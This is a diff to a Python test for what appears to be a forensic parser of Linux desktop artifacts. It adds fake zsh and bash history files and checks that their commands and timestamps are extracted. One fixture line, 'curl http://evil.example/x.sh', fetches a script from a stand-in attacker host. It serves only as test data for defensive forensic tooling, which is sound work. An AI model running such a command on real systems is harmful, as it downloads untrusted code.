@@ -24,6 +24,8 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     ext.mkdir(parents=True)
     (ext / "manifest.json").write_text('{"manifest_version":3,"name":"Linux Ext","version":"1.0","permissions":["tabs"],"host_permissions":["<all_urls>"]}', encoding="utf-8")
     (root / "home/lha/.config/google-chrome/Default/Bookmarks").write_text('{"roots":{"bookmark_bar":{"type":"folder","name":"Bookmarks bar","children":[{"type":"url","id":"3","guid":"g1","name":"GitHub","url":"https://github.com","date_added":"13350000000000000"}]}}}', encoding="utf-8")
+    (root / "home/lha/.zsh_history").write_text(': 1700000000:5;curl http://evil.example/x.sh\n: 1700000060:0;ls\n', encoding="utf-8")
+    (root / "home/lha/.bash_history").write_text('#1700000100\nveracrypt secret.vc\n', encoding="utf-8")
     conn = sqlite3.connect(root / "home/lha/.config/google-chrome/Default/History")
     conn.execute("create table urls(id integer,url text,title text,visit_count integer,typed_count integer,last_visit_time integer,hidden integer)")
     conn.execute("insert into urls values(1,?,?,?,0,13350000000000000,0)",("https://example.com","Example",2))
@@ -48,4 +50,8 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     browser_rows=[json.loads(line) for line in (output / "linux_browser_sqlite.jsonl").read_text().splitlines() if line.strip()]
     history=next(row for row in browser_rows if row.get("record_type")=="mobile_browser_history")
     assert history["url"]=="https://example.com"
-    assert history["linux_browser_source"].endswith("Default/History")
+    assert history["linux_browser_source"].endswith("Default/History") 
+    config_rows=[json.loads(line) for line in (output / "linux_config_rows.jsonl").read_text().splitlines() if line.strip()]
+    shell_rows=[row for row in config_rows if row.get("config_type")=="shell_history"]
+    assert any(row.get("command")=="curl http://evil.example/x.sh" and row.get("timestamp_utc")=="2023-11-14T22:13:20+00:00" for row in shell_rows)
+    assert any(row.get("command")=="veracrypt secret.vc" and row.get("timestamp_utc")=="2023-11-14T22:15:00+00:00" for row in shell_rows)
